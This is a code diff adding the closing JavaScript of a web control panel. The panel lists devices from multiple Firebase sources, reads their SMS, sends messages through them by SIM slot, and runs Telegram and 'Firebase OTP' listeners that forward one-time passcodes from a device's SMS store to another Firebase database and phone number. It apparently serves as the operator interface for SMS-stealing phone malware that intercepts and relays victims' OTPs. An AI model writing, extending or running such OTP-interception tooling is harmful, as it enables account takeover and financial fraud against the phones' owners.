+
+    document.querySelectorAll('.tab').forEach(t => {
+      t.addEventListener('click', () => {
+        document.querySelectorAll('.tab').forEach(x => x.classList.remove('active'));
+        document.querySelectorAll('.tab-content').forEach(x => x.classList.remove('active'));
+        t.classList.add('active');
+        const id = 'tab' + (t.dataset.tab === 'push' ? 'Push' : 'Add');
+        const panel = document.getElementById(id);
+        if (panel) panel.classList.add('active');
+      });
+    });
+
+    const statusFilterEl = document.getElementById('statusFilter');
+    if (statusFilterEl) statusFilterEl.addEventListener('change', () => renderClients());
+    document.getElementById('btnViewDetails') && document.getElementById('btnViewDetails').addEventListener('click', () => {
+      detailsPanelOpen = !detailsPanelOpen;
+      const clientDetailBox = document.getElementById('clientDetailBox');
+      const btnViewDetails = document.getElementById('btnViewDetails');
+      if (detailsPanelOpen) {
+        clientDetailBox.classList.remove('client-detail-collapsed');
+        if (btnViewDetails) btnViewDetails.textContent = 'Hide details';
+      } else {
+        clientDetailBox.classList.add('client-detail-collapsed');
+        if (btnViewDetails) btnViewDetails.textContent = 'View details';
+      }
+    });
+    document.getElementById('saveDeviceComment').addEventListener('click', () => {
+      if (!selectedCompositeKey) return;
+      const text = (document.getElementById('deviceComment') || {}).value || '';
+      setDeviceComment(selectedCompositeKey, text.trim());
+      toast('Comment saved.');
+    });
+
+    pushDeviceId.addEventListener('change', () => { updatePushPanelForSource(); syncTelegramActiveDevice(); });
+    clientSearch.addEventListener('input', () => renderClients());
+    messageSearch.addEventListener('input', () => { renderMessages(); });
+    if (messageViewModeEl) messageViewModeEl.addEventListener('change', () => {
+      renderMessages();
+      updateMessageCount();
+      if (document.getElementById('chkLiveWatch') && document.getElementById('chkLiveWatch').checked) setupLiveWatch();
+    });
+
+    async function runRefreshMessages(ev) {
+      const mode = (messageViewModeEl && messageViewModeEl.value) || 'device';
+      const refreshAll = (mode === 'all' || mode === 'amount');
+      const forceFullDb = !!(ev && ev.shiftKey);
+      const firebaseIdxs = sources.map((s, i) => i).filter(i => sources[i] && sources[i].url);
+      let indicesToRefresh = [];
+      if (refreshAll) {
+        indicesToRefresh = firebaseIdxs;
+      } else if (selectedCompositeKey) {
+        const { sourceIndex } = parseCompositeKey(selectedCompositeKey);
+        if (sourceIndex >= 0 && sources[sourceIndex]) {
+          if (sources[sourceIndex].url) indicesToRefresh = [sourceIndex];
+          else {
+            renderMessages();
+            updateMessageCount();
+            return;
+          }
+        }
+      } else {
+        indicesToRefresh = firebaseIdxs;
+      }
+      if (!indicesToRefresh.length) {
+        renderMessages();
+        updateMessageCount();
+        return;
+      }
+      const { ok, err, partialUsed, fullCount } = await refreshFirebaseSources(indicesToRefresh, {
+        silent: false,
+        forceFull: refreshAll || forceFullDb,
+        partialMessages: !refreshAll && !forceFullDb
+      });
+      if (ok > 0) {
+        if (err) toast('Refreshed ' + ok + '; ' + err + ' failed.', 'error');
+        else if (refreshAll) toast('Refreshed full database for ' + ok + ' source(s).');
+        else if (forceFullDb) toast('Full database refresh (Shift).');
+        else if (partialUsed > 0 && !fullCount) toast('Messages updated (fast device fetch).');
+        else toast('Refreshed.');
+      }
+    }
+    document.getElementById('btnRefreshMessages').addEventListener('click', (ev) => runRefreshMessages(ev));
+    document.getElementById('btnDockRefresh').addEventListener('click', (ev) => runRefreshMessages(ev));
+
+    document.getElementById('chkLiveWatch') && document.getElementById('chkLiveWatch').addEventListener('change', () => {
+      setupLiveWatch();
+    });
+
+    document.getElementById('btnTelegramStart') && document.getElementById('btnTelegramStart').addEventListener('click', async () => {
+      const composite = (pushDeviceId && pushDeviceId.value.trim()) || selectedCompositeKey;
+      if (!composite) { toast('Select a device in “Send message → Device” first.', 'error'); return; }
+      const { sourceIndex, deviceId } = parseCompositeKey(composite);
+      const src = sources[sourceIndex];
+      if (!src || !src.url) { toast('That device must come from a Firebase source.', 'error'); return; }
+      const chRaw = (document.getElementById('telegramChannelId') || {}).value;
+      const det = src.det || {};
+      const body = {
+        firebase_url: normalizeFirebaseUrl(src.url),
+        device_id: deviceId,
+        firebase_auth: src.auth || firebaseAuth || '',
+        sim_slot: parseInt((telegramSimSlot && telegramSimSlot.value) || '0', 10) || 0,
+        sms_to_format: getSmsToFormatForApi(),
+        push_method: det.structureType === 'test3' ? 'user_data' : 'auto'
+      };
+      if (chRaw && String(chRaw).trim()) body.channel_id = parseInt(String(chRaw).trim(), 10);
+      try {
+        const res = await fetch(panelApiBase() + '/api/telegram/start', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(body) });
+        const j = await res.json().catch(() => ({}));
+        if (!res.ok || !j.ok) { toast(j.error || res.statusText, 'error'); return; }
+        toast('Telegram listener started — watch the terminal for [TELEGRAM RAW], [PARSE OUT], [PUSH] logs.');
+        pollTelegramStatus();
+      } catch (e) {
+        toast('Start failed: ' + e.message, 'error');
+      }
+    });
+
+    document.getElementById('btnTelegramStop') && document.getElementById('btnTelegramStop').addEventListener('click', async () => {
+      try {
+        await fetch(panelApiBase() + '/api/telegram/stop', { method: 'POST' });
+        toast('Telegram listener stopped.');
+        pollTelegramStatus();
+      } catch (e) {
+        toast('Stop failed: ' + e.message, 'error');
+      }
+    });
+
+    document.getElementById('btnFbOtpStart') && document.getElementById('btnFbOtpStart').addEventListener('click', async () => {
+      const composite = (pushDeviceId && pushDeviceId.value.trim()) || selectedCompositeKey;
+      if (!composite) { toast('Select a device in “Send message → Device” first.', 'error'); return; }
+      const { sourceIndex, deviceId } = parseCompositeKey(composite);
+      const src = sources[sourceIndex];
+      if (!src || !src.url) { toast('That device must come from a Firebase source.', 'error'); return; }
+      const det = src.det || {};
+      const sourcePaths = fbOtpSourcePathsForDevice(det, deviceId);
+      if (!sourcePaths.length) { toast('Could not determine SMS subtree for structure ' + (det.structureType || 'unknown'), 'error'); return; }
+      const destUrl = (document.getElementById('fbOtpDestUrl') || {}).value || '';
+      const destAuth = (document.getElementById('fbOtpDestAuth') || {}).value || '';
+      const destPhone = (document.getElementById('fbOtpDestPhone') || {}).value || '';
+      const destDevice = ((document.getElementById('fbOtpDestDevice') || {}).value || '').trim();
+      if (!destUrl.trim() || !destPhone.trim() || !destDevice.trim()) {
+        toast('Destination Firebase URL, phone, and device ID are required.', 'error');
+        return;
+      }
+      const body = {
+        source_firebase_url: normalizeFirebaseUrl(src.url),
+        source_firebase_auth: src.auth || firebaseAuth || '',
+        source_sms_paths: sourcePaths,
+        body_keys: fbOtpBodyKeysForDet(det),
+        dest_firebase_url: normalizeFirebaseUrl(destUrl),
+        dest_firebase_auth: String(destAuth || '').trim(),
+        dest_device_id: destDevice.trim(),
+        dest_phone: destPhone.trim(),
+        push_method: 'auto',
+        sim_slot: parseInt((telegramSimSlot && telegramSimSlot.value) || '0', 10) || 0,
+        sms_to_format: getSmsToFormatForApi()
+      };
+      try {
+        const res = await fetch(panelApiBase() + '/api/firebase-listen/start', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(body)
+        });
+        const j = await res.json().catch(() => ({}));
+        if (!res.ok || !j.ok) { toast(j.error || res.statusText, 'error'); return; }
+        toast('Firebase OTP listener started — watching ' + sourcePaths.join(' + '));
+        startFbOtpStatusPoll();
+      } catch (e) {
+        toast('Start failed: ' + e.message, 'error');
+      }
+    });
+
+    document.getElementById('btnFbOtpStop') && document.getElementById('btnFbOtpStop').addEventListener('click', async () => {
+      try {
+        await fetch(panelApiBase() + '/api/firebase-listen/stop', { method: 'POST' });
+        toast('Firebase OTP listener stopped.');
+        pollFbOtpStatus();
+      } catch (e) {
+        toast('Stop failed: ' + e.message, 'error');
+      }
+    });
+
+    startTelegramStatusPoll();
+    startFbOtpStatusPoll();
+    pollAiStatus();
+
+    document.addEventListener('visibilitychange', () => {
+      if (document.hidden) return;
+      const chk = document.getElementById('chkLiveWatch');
+      if (!chk || !chk.checked) return;
+      const idxs = getLiveSourceIndicesToRefresh();
+      if (idxs.length) refreshFirebaseSources(idxs, { silent: true });
+    });
+
+    document.getElementById('btnAiSend') && document.getElementById('btnAiSend').addEventListener('click', () => sendAiMessage());
+    document.getElementById('btnAiClear') && document.getElementById('btnAiClear').addEventListener('click', () => {
+      _aiHistory = [];
+      renderAiTranscript();
+    });
+    document.getElementById('aiInput') && document.getElementById('aiInput').addEventListener('keydown', (ev) => {
+      if (ev.key === 'Enter' && (ev.ctrlKey || ev.metaKey)) {
+        ev.preventDefault();
+        sendAiMessage();
+      }
+    });
+  </script>
+</body>
+</html>
